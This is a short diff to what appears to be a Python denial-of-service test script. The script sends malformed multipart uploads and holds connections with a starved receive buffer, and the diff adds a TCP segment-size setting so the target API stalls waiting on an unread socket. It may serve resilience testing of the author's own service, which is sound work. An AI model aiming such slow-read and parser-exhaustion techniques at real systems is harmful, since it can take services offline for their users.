@@ -61,6 +61,9 @@ def filled(part: bytes) -> bytes:
 
 TINY_PARTS = filled(b"--x\r\n\r\n\r\n")
 ODD_HEADERS = filled(b'--x\r\nContent-Disposition: form-data; a="' + b"=? " * 2710 + b'"\r\n\r\n\r\n')
+# The bytes in a packet on a network with jumbo frames, which Fargate has too. In the API's own network they would be
+# 64 KB: the kernel's buffer grows with them, the whole script fits into it, and the API never waits for the reader.
+SEGMENT = 8961
 SENDER = b"somebody-new@example.com"
 FILE_HEAD = b'--x\r\nContent-Disposition: form-data; name="email"; filename="a.eml"\r\n\r\nFrom: ' + SENDER + b"\r\n\r\n"
 
@@ -101,6 +104,7 @@ async def attack_connection(kind: str, forms: list, who: int, ports: set[int], s
         sock.setblocking(False)
         if kind == "nobody-unread":
             sock.setsockopt(socket.SOL_SOCKET, socket.SO_RCVBUF, 2304)
+            sock.setsockopt(socket.IPPROTO_TCP, socket.TCP_MAXSEG, SEGMENT)
         try:
             await asyncio.wait_for(loop.sock_connect(sock, (TARGET.hostname, TARGET.port or 80)), 10)
             port = sock.getsockname()[1]
